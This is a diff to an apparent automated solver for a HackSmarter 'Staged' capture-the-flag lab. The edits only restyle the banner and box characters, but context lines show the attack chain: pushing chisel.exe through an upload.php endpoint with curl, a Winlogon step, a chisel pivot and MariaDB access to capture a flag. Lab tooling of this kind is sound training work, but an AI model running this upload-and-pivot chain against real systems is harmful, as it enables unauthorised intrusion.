@@ -103,12 +103,11 @@ Then check with:  getent hosts web.hacksmarter sqlsrv.hacksmarter
 and run this script again.""".format(host=WEB_HOST)
 
 BANNER_LINES = [
-    r"   _____ _____  _      _____ ______ _____  ",
-    r"  / ____|  __ \| |    / ____|  ____|  __ \ ",
-    r" | (___ | |__) | |   | |  __| |__  | |  | |",
-    r"  \___ \|  ___/| |   | | |_ |  __| | |  | |",
-    r"  ____) | |    | |___| |__| | |____| |__| |",
-    r" |_____/|_|    \_____/\_____|______|_____/ ",
+    r"  ____              _   ____            _   ",
+    r" | __ )  ___   ___ | |_| __ ) _ __ ___ | |_ ",
+    r" |  _ \ / _ \ / _ \| __|  _ \| '__/ _ \| __|",
+    r" | |_) | (_) | (_) | |_| |_) | | | (_) | |_ ",
+    r" |____/ \___/ \___/ \__|____/|_|  \___/ \__|",
 ]
 
 
@@ -217,7 +216,7 @@ def parse_creds():
 
 
 def detail(label, value):
-    print(f"      {c('90', '·')} {label:<13} {value}")
+    print(f"      {c('90', '-')} {label:<13} {value}")
 
 
 def print_section(title):
@@ -289,7 +288,7 @@ def resolve_chisel_server():
     if os.path.isfile(candidate) and os.access(candidate, os.X_OK):
         CHISEL_BIN = candidate
         return
-    print("      " + c("90", "·") + f" {'chisel':<13} " + yellow("not installed - downloading v" + CHISEL_VERSION))
+    print("      " + c("90", "-") + f" {'chisel':<13} " + yellow("not installed - downloading v" + CHISEL_VERSION))
     os.makedirs(TMP_DIR, exist_ok=True)
     gz = os.path.join(TMP_DIR, "chisel_linux.gz")
     r = run(["curl", "-sL", "--fail", "-o", gz, CHISEL_LINUX_URL], timeout=180)
@@ -311,7 +310,7 @@ def ensure_db_client():
         return "pymysql " + getattr(pymysql, "__version__", "")
     except ImportError:
         pass
-    print("      " + c("90", "·") + f" {'db client':<13} " + yellow("pymysql missing - running `pip install --user pymysql`"))
+    print("      " + c("90", "-") + f" {'db client':<13} " + yellow("pymysql missing - running `pip install --user pymysql`"))
     base = [sys.executable, "-m", "pip", "install", "--user", "--quiet"]
     for extra in ([], ["--break-system-packages"]):
         try:
@@ -347,7 +346,7 @@ def preflight():
     try:
         socket.gethostbyname(DB_HOST)
     except socket.gaierror:
-        print("      " + c("90", "·") + f" {'sqlsrv host':<13} " + yellow(
+        print("      " + c("90", "-") + f" {'sqlsrv host':<13} " + yellow(
             "warning: sqlsrv.hacksmarter does not resolve on Kali (the Windows client resolves it)"))
     detail("tun0", get_tun0_ip())
     kind, who = ensure_shell()
@@ -461,7 +460,7 @@ def ensure_chisel_uploaded():
         return
     local = find_local_windows_chisel()
     if not local:
-        print("      " + c("90", "·") + f" {'chisel.exe':<13} " + yellow("not found locally - downloading v" + CHISEL_VERSION))
+        print("      " + c("90", "-") + f" {'chisel.exe':<13} " + yellow("not found locally - downloading v" + CHISEL_VERSION))
         local = download_windows_chisel()
     detail("upload", f"upload.php <- {os.path.basename(local)} ({os.path.getsize(local) // 1024} KB)")
     r = run(["curl", "-s", "-m", "180", "-F", "fileToUpload=@" + local, UPLOAD_URL], timeout=200)
@@ -624,22 +623,22 @@ def print_banner():
     print()
     for i, line in enumerate(BANNER_LINES):
         print(c(palette[i % len(palette)], line))
-    print("  " + bold("HackSmarter · Staged") + dim("  —  upload → Winlogon → chisel pivot → MariaDB"))
-    print("  " + dim("─" * 68))
+    print("  " + bold("Boot2root By SyntropySec.") + dim("  |  HackSmarter Staged"))
+    print("  " + dim("-" * 68))
 
 
 def print_flag_box(flag):
     w = max(62, len(flag) + 10)
     if w % 2:
         w += 1
-    side = "║"
+    side = "|"
     print()
-    print("  " + green("╔" + "═" * w + "╗"))
+    print("  " + green("+" + "-" * w + "+"))
     print("  " + green(side) + c("1;32", "FLAG CAPTURED".center(w)) + green(side))
-    print("  " + green("╠" + "═" * w + "╣"))
+    print("  " + green("+" + "-" * w + "+"))
     print("  " + green(side) + c("1;33", flag.center(w)) + green(side))
-    print("  " + green("╚" + "═" * w + "╝"))
-    print(dim("  evidence: out/step4_flag.txt  ·  gg — Staged is solved."))
+    print("  " + green("+" + "-" * w + "+"))
+    print(dim("  evidence: out/step4_flag.txt - gg, Staged is solved."))
 
 
 # --------------------------------------------------------------------------- #
